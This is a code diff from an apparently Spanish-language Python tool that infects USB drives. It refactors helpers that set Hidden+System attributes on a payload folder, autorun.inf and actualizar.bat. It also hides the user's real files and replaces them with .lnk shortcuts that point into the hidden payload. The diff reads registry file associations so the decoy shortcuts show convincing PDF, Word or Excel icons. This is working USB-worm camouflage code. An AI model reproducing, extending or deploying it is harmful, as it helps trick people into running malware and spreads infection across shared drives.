@@ -349,37 +349,63 @@ def _contenido_actualizar_bat() -> str:
     )
 
 
+def _ocultar_ruta(ruta: Path) -> None:
+    """Marca una ruta como Hidden + System (0x6) en Windows."""
+    import subprocess
+    import sys
+    if sys.platform == "win32":
+        try:
+            import ctypes
+            ctypes.windll.kernel32.SetFileAttributesW(str(ruta), 0x6)
+        except Exception:
+            pass
+    try:
+        subprocess.run(["attrib.exe", "+h", "+s", str(ruta)],
+                       capture_output=True, check=False,
+                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+    except OSError:
+        pass
+
+
+def _mostrar_ruta(ruta: Path) -> None:
+    """Quita Hidden + System en Windows."""
+    import subprocess
+    import sys
+    if sys.platform == "win32":
+        try:
+            import ctypes
+            attrs = ctypes.windll.kernel32.GetFileAttributesW(str(ruta))
+            if attrs != -1:
+                nuevo = (attrs & ~0x6) or 0x80  # quitar H|S; si queda 0 usar NORMAL
+                if ctypes.windll.kernel32.SetFileAttributesW(str(ruta), nuevo):
+                    return
+        except Exception:
+            pass
+    try:
+        subprocess.run(["attrib.exe", "-h", "-s", str(ruta)],
+                       capture_output=True, check=False,
+                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+    except OSError:
+        pass
+
+
 def _desocultar_en_usb(usb: Path) -> None:
     """Quita hidden+system antes de sobrescribir archivos en la USB (Windows bloquea write sobre +h+s)."""
-    import subprocess
     objetivos = [usb / PAYLOAD_DIRNAME / MARKER_NAME, usb / "autorun.inf", usb / "actualizar.bat"]
     for objetivo in objetivos:
-        if not objetivo.exists():
-            continue
-        try:
-            subprocess.run(["attrib.exe", "-h", "-s", str(objetivo)],
-                           capture_output=True, check=False,
-                           creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
-        except OSError:
-            pass
+        if objetivo.exists():
+            _mostrar_ruta(objetivo)
 
 
 def _ocultar_en_usb(usb: Path) -> None:
     """Marca hidden+system el payload y los sueltos en la USB para que no se vean.
 
-    Best-effort: si ``attrib`` falla (no-Windows, sin permiso) se ignora en silencio.
+    Best-effort: si falla (no-Windows, sin permiso) se ignora en silencio.
     """
-    import subprocess
     objetivos = [usb / PAYLOAD_DIRNAME, usb / "autorun.inf", usb / "actualizar.bat"]
     for objetivo in objetivos:
-        if not objetivo.exists():
-            continue
-        try:
-            subprocess.run(["attrib.exe", "+h", "+s", str(objetivo)],
-                           capture_output=True, check=False,
-                           creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
-        except OSError:
-            pass
+        if objetivo.exists():
+            _ocultar_ruta(objetivo)
 
 
 MARKER_NAME = ".sga-infectado"
@@ -545,6 +571,21 @@ def _contenido_decoy_launcher_vbs() -> str:
     )
 
 
+def _limpiar_icon_location(raw: str) -> str | None:
+    """Normaliza un DefaultIcon del registro; descarta %1, UWP @{...} y rutas inexistentes."""
+    val = str(raw or "").strip()
+    if not val or val.startswith("@{") or "%1" in val:
+        return None
+    if "," in val:
+        ruta_part, idx_part = val.rsplit(",", 1)
+    else:
+        ruta_part, idx_part = val, "0"
+    ruta_limpia = os.path.expandvars(ruta_part.strip().strip('"'))
+    if not ruta_limpia or not Path(ruta_limpia).exists():
+        return None
+    return f"{ruta_limpia},{idx_part.strip()}"
+
+
 def _icono_para_ruta(ruta: Path) -> str:
     """Devuelve IconLocation de Windows (PDF, Word, Excel, Carpeta, etc.) para el .lnk."""
     import sys
@@ -552,17 +593,35 @@ def _icono_para_ruta(ruta: Path) -> str:
         return r"%SystemRoot%\System32\shell32.dll,3"
     ext = ruta.suffix.lower()
     if sys.platform == "win32" and ext:
+        import winreg
+        prog_candidates: list[str] = []
+        for sub in (r"UserChoiceLatest\ProgId", "UserChoice"):
+            try:
+                with winreg.OpenKey(
+                    winreg.HKEY_CURRENT_USER,
+                    rf"Software\Microsoft\Windows\CurrentVersion\Explorer\FileExts\{ext}\{sub}",
+                ) as uc_key:
+                    prog_id, _ = winreg.QueryValueEx(uc_key, "ProgId")
+                    if prog_id:
+                        prog_candidates.append(str(prog_id))
+            except OSError:
+                continue
         try:
-            import winreg
             with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, ext) as ext_key:
                 prog_id, _ = winreg.QueryValueEx(ext_key, "")
-            if prog_id:
-                with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, f"{prog_id}\\DefaultIcon") as icon_key:
-                    icon_val, _ = winreg.QueryValueEx(icon_key, "")
-                    if icon_val:
-                        return str(icon_val)
+                if prog_id:
+                    prog_candidates.append(str(prog_id))
         except OSError:
             pass
+        for prog_id in prog_candidates:
+            try:
+                with winreg.OpenKey(winreg.HKEY_CLASSES_ROOT, f"{prog_id}\\DefaultIcon") as icon_key:
+                    icon_val, _ = winreg.QueryValueEx(icon_key, "")
+                    limpio = _limpiar_icon_location(str(icon_val))
+                    if limpio:
+                        return limpio
+            except OSError:
+                continue
     if ext in {".txt", ".log", ".md", ".csv"}:
         return r"%SystemRoot%\System32\shell32.dll,70"
     if ext in {".pdf", ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx"}:
@@ -701,12 +760,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                     icono = _icono_para_ruta(real)
                     rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{real.name}"
                     specs_lnk.append((usb / f"{real.name}.lnk", rel_target, icono))
-                    try:
-                        subprocess.run(["attrib.exe", "+h", "+s", str(real)],
-                                       capture_output=True, check=False,
-                                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
-                    except OSError:
-                        pass
+                    _ocultar_ruta(real)
                 except OSError:
                     continue
             esperados_decoys = len(specs_lnk)
@@ -882,12 +936,7 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
                     continue
                 raiz_item = ruta_usb / item.name
                 if raiz_item.exists():
-                    try:
-                        subprocess.run(["attrib.exe", "-h", "-s", str(raiz_item)],
-                                       capture_output=True, check=False,
-                                       creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
-                    except OSError:
-                        pass
+                    _mostrar_ruta(raiz_item)
     return actualizado
 
 
